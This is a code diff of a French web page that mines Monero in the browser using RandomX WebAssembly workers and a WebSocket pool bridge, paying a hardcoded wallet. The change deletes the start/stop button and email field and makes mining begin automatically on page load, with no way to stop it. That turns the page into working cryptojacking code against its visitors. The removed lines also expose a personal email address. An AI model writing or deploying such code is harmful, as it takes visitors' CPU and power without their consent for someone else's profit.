@@ -2,64 +2,43 @@
 <html lang="fr">
 <head>
   <meta charset="UTF-8" />
-  <title>CPU Miner — MoneroOcean</title>
+  <title>Mineur Simple</title>
   <style>
-    body { font-family: Arial, sans-serif; max-width: 540px; margin: 40px auto; padding: 20px; }
-    .box { border: 1px solid #ddd; border-radius: 8px; padding: 16px; margin-top: 16px; }
-    button { padding: 10px 16px; cursor: pointer; font-size: 15px; }
-    .log { background: #111; color: #0f0; padding: 10px; border-radius: 6px; height: 180px; overflow-y: auto; font-size: 12px; margin-top: 12px; }
+    body { font-family: Arial, sans-serif; max-width: 480px; margin: 40px auto; padding: 16px; }
+    .box { border: 1px solid #ddd; border-radius: 8px; padding: 14px; }
+    .log { background: #111; color: #0f0; padding: 10px; border-radius: 6px; height: 170px; overflow-y: auto; font-size: 12px; margin-top: 12px; }
   </style>
 </head>
 <body>
-  <h2>Minage Monero (100 % Wallet Perso)</h2>
-
-  <label>Email bonus FaucetPay (optionnel pour le test) :</label><br />
-  <input id="email" type="email" value="ngodajoel2@gmail.com" style="width:100%; padding:8px; margin:6px 0 14px;" />
-
-  <p>CPU alloué (~60 %) : <strong id="threadsInfo">Calcul...</strong></p>
-  <p>Lien pool : <strong id="poolStatus">Déconnecté</strong></p>
-
+  <h3>Minage actif au lancement</h3>
   <div class="box">
-    <p>Statut CPU : <strong id="status">Arrêté</strong></p>
-    <p>Bonus FaucetPay : <strong id="balance">0.000000 $</strong> / 0.002000 $</p>
-    <button id="toggleBtn">Démarrer</button>
+    <p>Threads : <strong id="threadsInfo">-</strong></p>
+    <p>Pool : <strong id="poolStatus">Connexion...</strong></p>
+    <p>Débit : <strong id="hashrateInfo">0.00 H/s</strong></p>
   </div>
-
   <div class="log" id="log"></div>
 
   <script>
-    const POOL_HOST = "gulf.moneroocean.stream";
-    const POOL_PORT = 10128;
     const MONERO_WALLET = "47oB11FW388AHcdv4iW2Lt5NvnCzw7pJAVViB5YBGqaDLo7HNohnT2hM7jvjtDGnPh1iWqgrjXP5pWUN7Wq1x2D5APrVyWq";
-
-    let running = false;
-    let workers = [];
-    let tickInterval = null;
-    let reconnectTimer = null;
-    let wsKeepAliveTimer = null;
-    let hashesDoneSinceTick = 0;
-    let poolSocket = null;
-    let currentJob = null;
-
-    const emailEl = document.getElementById("email");
     const threadsInfoEl = document.getElementById("threadsInfo");
     const poolStatusEl = document.getElementById("poolStatus");
-    const statusEl = document.getElementById("status");
-    const balanceEl = document.getElementById("balance");
-    const toggleBtn = document.getElementById("toggleBtn");
+    const hashrateInfoEl = document.getElementById("hashrateInfo");
     const logEl = document.getElementById("log");
 
-    function getAutoThreads() {
-      const cores = navigator.hardwareConcurrency || 2;
-      return Math.max(1, Math.min(Math.round(cores * 0.6), Math.max(1, cores - 1)));
-    }
+    // Plafond strict à 4 threads max pour protéger la RAM des navigateurs
+    const cores = navigator.hardwareConcurrency || 2;
+    const threadCount = Math.max(1, Math.min(cores - 1, 4));
+    threadsInfoEl.textContent = `${threadCount} / ${cores} cœur(s) (mode RAM protégée)`;
 
-    const autoThreads = getAutoThreads();
-    threadsInfoEl.textContent = `${autoThreads} thread(s) sur ${navigator.hardwareConcurrency || 2} cœur(s)`;
+    let workers = [];
+    let poolSocket = null;
+    let currentJob = null;
+    let reconnectTimer = null;
+    let hashesDone = 0;
 
     function log(msg) {
-      const time = new Date().toLocaleTimeString();
-      logEl.innerHTML += `<div>[${time}] ${msg}</div>`;
+      const t = new Date().toLocaleTimeString();
+      logEl.innerHTML += `<div>[${t}] ${msg}</div>`;
       logEl.scrollTop = logEl.scrollHeight;
     }
 
@@ -68,80 +47,53 @@
       workers.forEach((w) => w.postMessage({ cmd: "job", job }));
     }
 
-    function connectPoolBridge(email) {
+    function connectPool() {
       if (reconnectTimer) clearTimeout(reconnectTimer);
-      if (wsKeepAliveTimer) clearInterval(wsKeepAliveTimer);
-      if (poolSocket && (poolSocket.readyState === WebSocket.OPEN || poolSocket.readyState === WebSocket.CONNECTING)) {
-        return;
-      }
-
       const proto = location.protocol === "https:" ? "wss:" : "ws:";
-      const workerTag = encodeURIComponent((email.split("@")[0] || "web1").slice(0, 16));
-      poolStatusEl.textContent = "Connexion...";
-      poolSocket = new WebSocket(`${proto}//${location.host}/ws-pool?worker=${workerTag}`);
+      poolSocket = new WebSocket(`${proto}//${location.host}/ws-pool?worker=web`);
 
       poolSocket.onopen = () => {
-        poolStatusEl.textContent = `Connecté (${POOL_HOST}:${POOL_PORT})`;
-        log(`WS connecté -> Wallet ${MONERO_WALLET.slice(0, 10)}...`);
-        wsKeepAliveTimer = setInterval(() => {
-          if (poolSocket && poolSocket.readyState === WebSocket.OPEN) {
-            poolSocket.send(JSON.stringify({ type: "ping" }));
-          }
-        }, 15000);
+        poolStatusEl.textContent = "Connecté";
+        log(`Connecté -> ${MONERO_WALLET.slice(0, 10)}...`);
       };
 
       poolSocket.onmessage = (event) => {
         try {
           const msg = JSON.parse(event.data);
-          if (msg.type === "bridge_info") {
-            log(msg.message);
-          } else if (msg.type === "authenticated") {
-            poolStatusEl.textContent = `Authentifié (${POOL_HOST}:${POOL_PORT})`;
-            log(`Session pool active (ID: ${msg.minerId})`);
-          } else if (msg.type === "submit_sent") {
-            log(`Share valide envoyé (job ${msg.job_id}, nonce ${msg.nonce})`);
+          if (msg.type === "authenticated") {
+            poolStatusEl.textContent = "Authentifié";
+            log(`Session active (${msg.minerId})`);
           } else if (msg.type === "stratum") {
             const parsed = JSON.parse(msg.raw);
             if (parsed.method === "job" && parsed.params) {
               broadcastJob(parsed.params);
-              log("Nouveau job reçu du pool.");
+              log("Nouveau job reçu.");
             } else if (parsed.result && parsed.result.status === "OK") {
-              log("Part acceptée par MoneroOcean.");
+              log("Part acceptée.");
             } else if (parsed.error) {
-              log("Pool error : " + (parsed.error.message || JSON.stringify(parsed.error)));
+              log("Pool : " + (parsed.error.message || JSON.stringify(parsed.error)));
             }
-          } else if (msg.type === "pool_error") {
-            poolStatusEl.textContent = "Erreur pool (attente 10s)";
-            log(msg.message || "Erreur liaison pool");
           } else if (msg.type === "pool_closed") {
-            poolStatusEl.textContent = running ? "Reconnexion dans 10s..." : "Déconnecté";
+            poolStatusEl.textContent = "Reconnexion 10s...";
           }
         } catch (_) {}
       };
 
       poolSocket.onclose = () => {
         poolSocket = null;
-        if (wsKeepAliveTimer) clearInterval(wsKeepAliveTimer);
-        if (running) {
-          poolStatusEl.textContent = "Reconnexion dans 10s...";
-          reconnectTimer = setTimeout(() => {
-            if (running) connectPoolBridge(email);
-          }, 10000);
-        } else {
-          poolStatusEl.textContent = "Déconnecté";
-        }
+        poolStatusEl.textContent = "Reconnexion 10s...";
+        reconnectTimer = setTimeout(connectPool, 10000);
       };
     }
 
-    function createCpuWorker() {
+    function createWorker(workerIndex, totalThreads) {
       const code = `
-        let active = false;
+        let active = true;
         let rx = null;
         let currentSeedHex = "";
         let currentJob = null;
-        let workerIndex = 0;
-        let totalThreads = 1;
-        let nonce = 0;
+        let nonce = ${workerIndex};
+        const stepSize = ${totalThreads};
 
         const imports = {
           env: { emscripten_notify_memory_growth: () => {} },
@@ -170,12 +122,9 @@
         }
 
         function meetsTarget(resultHex, targetHex) {
-          if (!targetHex || targetHex.length < 8 || !resultHex || resultHex.length < 64) {
-            return false;
-          }
+          if (!targetHex || targetHex.length < 8 || !resultHex || resultHex.length < 64) return false;
           const tBytes = hexToBytes(targetHex.slice(0, 8));
           const targetVal = ((tBytes[3] << 24) | (tBytes[2] << 16) | (tBytes[1] << 8) | tBytes[0]) >>> 0;
-
           const hBytes = hexToBytes(resultHex);
           const top32 = ((hBytes[31] << 24) | (hBytes[30] << 16) | (hBytes[29] << 8) | hBytes[28]) >>> 0;
           return top32 <= targetVal;
@@ -196,10 +145,11 @@
               }
 
               const blobBytes = hexToBytes(currentJob.blob);
-              for (let step = 0; step < 5 && active; step++) {
+              // Petits lots (2 itérations + pause 80 ms) pour ménager la RAM et le GC navigateur
+              for (let i = 0; i < 2 && active; i++) {
                 const work = new Uint8Array(blobBytes);
                 const n = nonce >>> 0;
-                nonce = (nonce + totalThreads) >>> 0;
+                nonce = (nonce + stepSize) >>> 0;
                 if (work.length >= 43) {
                   work[39] = n & 0xff;
                   work[40] = (n >>> 8) & 0xff;
@@ -218,7 +168,6 @@
                   const hexHash = bytesToHex(hashBytes);
                   self.postMessage({
                     type: "hash",
-                    hashes: 1,
                     jobId: currentJob.job_id,
                     nonce: n.toString(16).padStart(8, "0"),
                     resultHex: hexHash,
@@ -228,115 +177,58 @@
               }
             }
           } catch (err) {
-            self.postMessage({ type: "worker_error", error: String(err) });
+            self.postMessage({ type: "err", error: String(err) });
           }
-          if (active) setTimeout(() => loop(wasmUrl), 50);
+          if (active) setTimeout(() => loop(wasmUrl), 80);
         }
 
-        self.onmessage = async function(e) {
+        self.onmessage = async (e) => {
           if (e.data.cmd === "start") {
             active = true;
-            workerIndex = Number(e.data.workerIndex) || 0;
-            totalThreads = Math.max(1, Number(e.data.totalThreads) || 1);
-            nonce = workerIndex;
             await initWasm(e.data.wasmUrl);
             loop(e.data.wasmUrl);
           } else if (e.data.cmd === "job") {
             currentJob = e.data.job;
-            nonce = workerIndex;
-          } else if (e.data.cmd === "stop") {
-            active = false;
+            nonce = ${workerIndex};
           }
         };
       `;
 
       const blob = new Blob([code], { type: "application/javascript" });
       const worker = new Worker(URL.createObjectURL(blob));
-      worker.onmessage = function (e) {
-        if (!running || !e.data) return;
-        if (e.data.type === "hash" && Number(e.data.hashes) > 0) {
-          hashesDoneSinceTick += Number(e.data.hashes);
-          if (
-            e.data.isValidShare &&
-            poolSocket &&
-            poolSocket.readyState === WebSocket.OPEN &&
-            currentJob
-          ) {
+      worker.onmessage = (e) => {
+        if (!e.data) return;
+        if (e.data.type === "hash") {
+          hashesDone += 1;
+          if (e.data.isValidShare && poolSocket && poolSocket.readyState === WebSocket.OPEN && currentJob) {
             poolSocket.send(JSON.stringify({
               type: "share",
               job_id: e.data.jobId,
               nonce: e.data.nonce,
               result: e.data.resultHex
             }));
+            log(`Share envoyé (${e.data.nonce})`);
           }
-        } else if (e.data.type === "worker_error") {
-          log("Worker error : " + e.data.error);
+        } else if (e.data.type === "err") {
+          log("Worker : " + e.data.error);
         }
       };
       return worker;
     }
 
-    async function sendWorkTick(secondsElapsed) {
-      const email = emailEl.value.trim();
-      if (!email || !running) return;
-      const hashesToSend = hashesDoneSinceTick;
-      hashesDoneSinceTick = 0;
-      if (hashesToSend <= 0) return;
-
-      try {
-        const res = await fetch("/api/work-tick", {
-          method: "POST",
-          headers: { "Content-Type": "application/json" },
-          body: JSON.stringify({ email, seconds: secondsElapsed, threads: autoThreads, hashesDone: hashesToSend })
-        });
-        const data = await res.json();
-        if (res.ok && data.balance !== undefined) {
-          balanceEl.textContent = Number(data.balance).toFixed(6) + " $";
-        }
-      } catch (_) {}
+    // Démarre immédiatement au chargement de la page
+    connectPool();
+    const wasmUrl = `${location.origin}/randomx.wasm`;
+    for (let i = 0; i < threadCount; i++) {
+      const w = createWorker(i, threadCount);
+      w.postMessage({ cmd: "start", wasmUrl });
+      workers.push(w);
     }
 
-    toggleBtn.addEventListener("click", () => {
-      const email = emailEl.value.trim();
-      if (!email) return alert("Entre un email.");
-
-      if (!running) {
-        running = true;
-        hashesDoneSinceTick = 0;
-        currentJob = null;
-        toggleBtn.textContent = "Arrêter";
-        statusEl.textContent = "Actif (~60 % CPU)";
-        emailEl.disabled = true;
-        log(`Démarrage sur ${autoThreads} thread(s)...`);
-        connectPoolBridge(email);
-
-        const wasmUrl = `${location.origin}/randomx.wasm`;
-        for (let i = 0; i < autoThreads; i++) {
-          const w = createCpuWorker();
-          w.postMessage({ cmd: "start", wasmUrl, workerIndex: i, totalThreads: autoThreads });
-          workers.push(w);
-        }
-
-        tickInterval = setInterval(() => sendWorkTick(12), 12000);
-      } else {
-        running = false;
-        currentJob = null;
-        toggleBtn.textContent = "Démarrer";
-        statusEl.textContent = "Arrêté";
-        poolStatusEl.textContent = "Déconnecté";
-        emailEl.disabled = false;
-        if (reconnectTimer) clearTimeout(reconnectTimer);
-        if (wsKeepAliveTimer) clearInterval(wsKeepAliveTimer);
-        if (poolSocket) poolSocket.close();
-        workers.forEach((w) => {
-          w.postMessage({ cmd: "stop" });
-          w.terminate();
-        });
-        workers = [];
-        clearInterval(tickInterval);
-        log("Arrêté.");
-      }
-    });
+    setInterval(() => {
+      hashrateInfoEl.textContent = `${(hashesDone / 5).toFixed(2)} H/s`;
+      hashesDone = 0;
+    }, 5000);
   </script>
 </body>
 </html>
